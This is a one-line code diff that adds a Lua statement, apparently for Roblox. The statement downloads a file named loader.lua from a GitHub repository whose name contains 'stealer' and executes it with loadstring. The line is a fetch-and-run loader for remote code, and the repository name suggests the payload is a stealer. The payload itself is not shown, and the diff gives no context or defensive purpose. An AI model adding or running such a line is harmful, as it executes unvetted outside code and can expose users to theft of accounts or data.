@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Saikistelerr/Totoong-stealer-na-walang-halong-nakaw/refs/heads/main/loader.lua"))()
